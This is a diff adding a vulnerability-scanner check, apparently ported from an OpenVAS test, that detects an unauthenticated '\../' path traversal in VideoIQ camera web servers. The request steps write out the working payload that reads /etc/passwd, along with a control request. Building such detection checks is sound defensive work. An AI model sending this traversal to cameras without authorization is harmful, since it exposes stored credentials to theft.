@@ -1,0 +1,97 @@
+# VideoIQ cameras — local file inclusion through a "\../" traversal in the request path
+#
+# The embedded web server of VideoIQ cameras resolves a path made of "\../" segments, so any file of the
+# camera (including /etc/passwd) can be read without a login. No CVE is assigned.
+#
+# Detection (QoD 75): GET /\../\../\../\../\../\../\../\../\../\../\../etc/passwd (sent verbatim over tcp_connect so
+# the dots and backslashes survive) must return a root account line root:<x>:0:0: . A control request for
+# a random non-existent file through the same traversal must NOT return one (a service that answers every
+# request with a password file is a honeypot, not this bug).
+#
+# The verdict is computed in a script so the account line (it can hold a password hash) is never copied
+# into the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_videoiq_camera_lfi_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control (honeypot rejection) and an exact account-line
+# pattern instead of a loose file-content match. Only the Linux file is probed (the cameras run Linux).
+uid: 4c6a4ea5-5f66-4a55-9b9c-6f8c4a5a2f0d
+name: "VideoIQ camera local file inclusion"
+description: |
+  Detects the unauthenticated local file inclusion in the web server of VideoIQ cameras, which opens
+  files named through a path of "\../" segments without restricting them to a directory.
+
+  The test requests such a path to /etc/passwd, sent verbatim over a raw connection, and reports the
+  finding when the reply holds a root account line of that file. A control request that asks for a random
+  non-existent file through the same path must not return such a line, which rules out services that
+  answer everything with a password file. The camera's files are only read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [videoiq, camera, embedded, lfi, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.videoiq.com/"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis-" + rand_hex(6) + ".conf" }
+    store_as: q
+
+  - id: init-lfi
+    action: set_var
+    var_name: lfi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: lfi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /\\../\\../\\../\\../\\../\\../\\../\\../\\../\\../\\../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: lfi
+
+  - id: ctl
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'lfi.connected == true && type_of(lfi.banner) == "string" && ereg("root:[^:\\r\\n]*:0:0:", lfi.banner)'
+    send: "GET /\\../\\../\\../\\../\\../\\../\\../\\../\\../\\../\\../etc/{{q.ctl}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  # The verdict is computed here so the account line (it can hold a password hash) is never copied into
+  # the finding: the match below reads a plain boolean.
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'lfi.connected == true && ctl.connected == true && type_of(lfi.banner) == "string" && type_of(ctl.banner) == "string"'
+    code: |
+      #{ ok: ereg("root:[^:\\r\\n]*:0:0:", lfi.banner) && !ereg("root:[^:\\r\\n]*:0:0:", ctl.banner) }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "VideoIQ camera local file inclusion"
+        description: "The web server of this VideoIQ camera returned a root account line for a path of backslash-dot-dot segments leading to /etc/passwd, while the same path to a random file name returned none: any file of the camera, including its stored credentials, can be read without a login."
+        remediation: "Install a firmware update from the vendor if one exists, otherwise restrict access to the camera web interface to a trusted network; change the camera passwords after exposure."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /<11 x \\../>etc/passwd on port {{port}} returned a root account line; a random file name did not"
+      stop: true
